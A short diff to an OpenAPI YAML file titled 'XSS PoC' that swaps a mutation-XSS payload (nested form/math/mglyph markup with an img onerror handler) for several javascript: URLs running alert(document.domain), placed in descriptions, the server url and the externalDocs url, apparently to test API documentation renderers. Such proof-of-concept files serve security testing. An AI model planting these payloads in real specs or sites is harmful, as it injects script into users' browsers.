@@ -1,6 +1,19 @@
-  openapi: 3.0.0
-  info:
-    version: 1.0.0
-    title: DOM XSS
-    description: '<form><math><mtext></form><form><mglyph><style></math><img src onerror=alert(document.domain)>'
-  paths: {}
+openapi: 3.0.0
+info:
+  title: "XSS PoC"
+  version: "1.0"
+  description: "[Click me](javascript:alert(document.domain))"
+servers:
+  - url: "javascript:alert(document.domain)//"
+    description: "XSS Server"
+paths:
+  /test:
+    get:
+      summary: "test endpoint"
+      description: "[Click](javascript:alert(document.domain))"
+      responses:
+        "200":
+          description: "ok"
+externalDocs:
+  description: "External"
+  url: "javascript:alert(document.domain)"
